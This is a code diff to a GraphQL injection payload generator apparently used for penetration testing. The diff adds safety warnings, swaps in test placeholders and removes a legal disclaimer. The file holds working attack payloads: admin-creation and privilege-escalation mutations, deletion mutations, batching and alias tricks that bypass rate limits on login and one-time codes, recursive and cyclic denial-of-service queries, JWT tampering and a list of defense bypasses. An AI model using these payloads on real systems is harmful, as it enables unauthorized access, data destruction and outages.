@@ -1,3 +1,8 @@
+const CHANGES_DATA = 'Changes data if it works. Run it only against records and accounts you created for the test, and undo it afterwards.'
+const DELETES_DATA = 'Deletes data for good if it works. Create the record first and use its id, never an existing one.'
+const HEAVY = 'Can slow or stop the server. Get approval for load tests, start with the smallest version and stop at the first sign of delay.'
+const SECRET_DATA = 'Can return passwords and keys. Stop at proof with your own test account and redact the values.'
+
 const GRAPHQL_INJECTION_CATEGORIES = {
   INTROSPECTION: 'Introspection Queries',
   FIELD_ENUMERATION: 'Field Enumeration',
@@ -135,6 +140,7 @@ const payloads = {
     },
     {
       name: 'Hidden Field Access',
+      warning: SECRET_DATA,
       description: 'Attempt to access internal or hidden fields',
       payload: `{
   user(id: "1") {
@@ -187,11 +193,12 @@ const payloads = {
   MUTATION_ABUSE: [
     {
       name: 'Create Admin User',
+      warning: CHANGES_DATA,
       description: 'Attempt to create administrative account',
       payload: `mutation {
   createUser(input: {
-    email: "attacker@evil.com"
-    password: "Password123"
+    email: "rootbook-test@pentest.example"
+    password: "{TEST_PASSWORD}"
     role: "admin"
     isAdmin: true
   }) {
@@ -205,9 +212,10 @@ const payloads = {
     },
     {
       name: 'Modify User Privileges',
+      warning: CHANGES_DATA,
       description: 'Escalate user privileges to admin',
       payload: `mutation {
-  updateUser(id: "1" input: {
+  updateUser(id: "{YOUR_TEST_USER_ID}", input: {
     role: "admin"
     isAdmin: true
     permissions: ["read", "write", "delete"]
@@ -220,14 +228,15 @@ const payloads = {
       explanation: 'Attempts to modify existing user roles without proper authorization checks.'
     },
     {
-      name: 'Delete Critical Data',
-      description: 'Attempt to delete important data',
+      name: 'Delete a Test Record',
+      warning: DELETES_DATA,
+      description: 'Check whether deleting needs the right permission',
       payload: `mutation {
-  deleteUser(id: "1") {
+  deleteUser(id: "{YOUR_TEST_USER_ID}") {
     success
     message
   }
-  deletePost(id: "100") {
+  deletePost(id: "{YOUR_TEST_POST_ID}") {
     success
     message
   }
@@ -235,32 +244,31 @@ const payloads = {
       explanation: 'Tests if deletion operations properly validate authorization and data ownership.'
     },
     {
-      name: 'Batch Mutation Attack',
-      description: 'Execute multiple mutations in single request',
+      name: 'Several Mutations at Once',
+      warning: CHANGES_DATA,
+      description: 'Run more than one change in a request',
       payload: `mutation {
-  createPost(input: {title: "Post1" content: "..."}) { id }
-  updatePost(id: "1" input: {published: true}) { id }
-  deletePost(id: "2") { success }
-  createComment(input: {postId: "1" text: "spam"}) { id }
+  a: updatePost(id: "{YOUR_TEST_POST_ID}", input: {title: "probe 1"}) { id }
+  b: updatePost(id: "{YOUR_TEST_POST_ID}", input: {title: "probe 2"}) { id }
 }`,
-      explanation: 'Multiple mutations in one request can bypass rate limiting and batch constraints.'
+      explanation: 'If both run, limits that count requests can be bypassed. The same trick works on login and one-time code mutations.'
     }
   ],
 
   BATCHING_ATTACKS: [
     {
-      name: 'Query Batching Bomb',
-      description: 'Send many queries in single request to cause resource exhaustion',
+      name: 'Query Batching',
+      description: 'Send several queries in one request',
       payload: `[
-  {query: "{user(id:"1") {id name}}"},
-  {query: "{user(id:"2") {id name}}"},
-  {query: "{user(id:"3") {id name}}"},
-  ...repeat 1000 times...
+  {"query": "{ __typename }"},
+  {"query": "{ __typename }"},
+  {"query": "{ __typename }"}
 ]`,
-      explanation: 'GraphQL batch query support allows sending hundreds of queries in one HTTP request, exhausting server resources.'
+      explanation: 'Three answers mean batching is on, so limits that count requests can be bypassed. There is no need to send more to prove it.'
     },
     {
       name: 'Recursive Alias Query',
+      warning: HEAVY,
       description: 'Create deep recursion through aliases',
       payload: `{
   a: user { friends { friends { friends { friends { id name } } } } }
@@ -270,23 +278,28 @@ const payloads = {
       explanation: 'Deep recursive queries can cause exponential data fetching and CPU consumption.'
     },
     {
-      name: 'Duplicate Query Fields',
-      description: 'Request same field multiple times',
+      name: 'Alias Overloading',
+      description: 'Ask for the same field under many names',
       payload: `{
-  user {
-    name name name name name
-    email email email email email
-    id id id id id
-    profile { bio bio bio bio bio }
-  }
+  a1: __typename
+  a2: __typename
+  a3: __typename
+  a4: __typename
+  a5: __typename
+  a6: __typename
+  a7: __typename
+  a8: __typename
+  a9: __typename
+  a10: __typename
 }`,
-      explanation: 'Duplicate fields force the server to compute the same data multiple times without caching benefits.'
+      explanation: 'Servers merge plain duplicate fields, but every alias is worked out separately. Ten accepted aliases show there is no low limit.'
     },
     {
       name: 'Large List Query',
-      description: 'Request maximum items without pagination',
+      warning: HEAVY,
+      description: 'Check whether the server limits the page size',
       payload: `{
-  users(limit: 999999999) {
+  users(limit: 1000) {
     id
     name
     email
@@ -301,7 +314,7 @@ const payloads = {
     }
   }
 }`,
-      explanation: 'Requesting extremely large result sets without pagination causes memory exhaustion.'
+      explanation: 'A full 1000 rows back means there is no useful limit. Nested lists multiply the work.'
     }
   ],
 
@@ -355,7 +368,8 @@ query {
     },
     {
       name: 'Fragment Recursion',
-      description: 'Create infinite recursion through fragments',
+      warning: HEAVY,
+      description: 'Check that circular fragments are rejected',
       payload: `fragment NodeFragment on Node {
   id
   parent {
@@ -368,7 +382,7 @@ query {
     ...NodeFragment
   }
 }`,
-      explanation: 'Circular fragment references cause infinite loops in query parsing or execution.'
+      explanation: 'The GraphQL standard requires servers to reject this before running it. A crash or timeout means an old or home-made server.'
     }
   ],
 
@@ -389,6 +403,7 @@ Variables: {"shouldSkip": false}`,
     },
     {
       name: 'Include Directive Injection',
+      warning: SECRET_DATA,
       description: 'Force inclusion of protected fields',
       payload: `query($shouldInclude: Boolean!) {
   user(id: "1") {
@@ -404,10 +419,10 @@ Variables: {"shouldInclude": true}`,
       explanation: 'Combining directives with variables to conditionally access sensitive fields.'
     },
     {
-      name: 'Custom Directive Injection',
-      description: 'Inject custom directives if server allows',
+      name: 'Unknown Directive Check',
+      description: 'See how the server treats a directive it does not know',
       payload: `{
-  user(id: "1") @bypassAuth {
+  user(id: "1") @rootbookProbe {
     id
     name
     email
@@ -415,13 +430,14 @@ Variables: {"shouldInclude": true}`,
     role
   }
 }`,
-      explanation: 'Some servers support custom directives. Injecting non-existent directives may bypass auth or validation.'
+      explanation: 'Servers should reject it. The error text can suggest the names of real directives.'
     }
   ],
 
   DOS_ATTACKS: [
     {
       name: 'Query Complexity Attack',
+      warning: HEAVY,
       description: 'Create query with extremely high complexity',
       payload: `{
   user {
@@ -452,6 +468,7 @@ Variables: {"shouldInclude": true}`,
     },
     {
       name: 'Cyclic Reference Query',
+      warning: HEAVY,
       description: 'Exploit cyclic object references',
       payload: `{
   user(id: "1") {
@@ -468,10 +485,11 @@ Variables: {"shouldInclude": true}`,
     }
   }
 }`,
-      explanation: 'Following cyclic relationships in data model causes infinite traversal attempts.'
+      explanation: 'Following cyclic relationships in data model multiplies the work with every level. Add one level at a time.'
     },
     {
       name: 'String Repetition Attack',
+      warning: HEAVY,
       description: 'Force massive string generation',
       payload: `{
   user {
@@ -481,9 +499,9 @@ Variables: {"shouldInclude": true}`,
     longText
     content
     comments {
-      text text text text text
+      t1: text t2: text t3: text
       author {
-        bio bio bio bio bio
+        b1: bio b2: bio b3: bio
       }
     }
   }
@@ -497,7 +515,7 @@ Variables: {"shouldInclude": true}`,
       name: 'JWT Token Tampering',
       description: 'Modify JWT claims in queries',
       payload: `query {
-  user(id: "1" token: "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9...") {
+  user(id: "1", token: "{TAMPERED_TOKEN}") {
     id
     name
     email
@@ -538,6 +556,7 @@ Variables: {"role": "admin"}`,
     },
     {
       name: 'Field-Level Authorization Bypass',
+      warning: SECRET_DATA,
       description: 'Request protected fields directly',
       payload: `{
   user(id: "1") {
@@ -602,44 +621,3 @@ export const GRAPHQL_DEFENSE_BYPASS = [
   { technique: 'Rate Limiting', bypass: 'Use batch queries or multiple aliases to hit multiple resources in one request' },
   { technique: 'Field Whitelisting', bypass: 'Try accessing fields through different types or aliases' }
 ];
-
-export const LEGAL_DISCLAIMER = `
-⚠️  LEGAL DISCLAIMER
-═════════════════════════════════════════════════════════════════════════════
-
-This GraphQL Injection generator is provided for EDUCATIONAL AND AUTHORIZED
-SECURITY TESTING PURPOSES ONLY.
-
-🚨 ILLEGAL USES:
-• Unauthorized testing on systems you don't own or have written permission to test
-• Extracting, stealing, or exfiltrating data without authorization
-• Denial of Service (DoS) attacks on production systems
-• Bypassing security controls to gain unauthorized access
-• Using this tool for malicious purposes or financial gain
-
-⚖️  CONSEQUENCES:
-• Criminal prosecution under computer fraud laws (CFAA in US, similar laws internationally)
-• Civil liability for damages to systems and data
-• Imprisonment up to 10 years and substantial fines ($250,000+)
-• Permanent criminal record affecting employment and reputation
-• Company liability if used on business systems without authorization
-
-✅ LEGAL USES:
-• Authorized penetration testing with written documented permission
-• Security research on systems you own or control
-• Educational learning in authorized lab environments
-• Bug bounty programs with proper scope and authorization
-• Responsible vulnerability disclosure through official channels
-
-By using this tool, you acknowledge:
-1. You have explicit written authorization to test any systems
-2. You understand the legal and criminal consequences of unauthorized access
-3. You will not use this for DoS attacks or resource exhaustion
-4. You will follow responsible disclosure practices
-5. You are solely responsible for any illegal use
-
-GraphQL testing is subject to same laws as Web Application testing.
-Unauthorized access is a federal crime regardless of intent.
-
-Always verify written authorization before conducting ANY security testing.
-`;
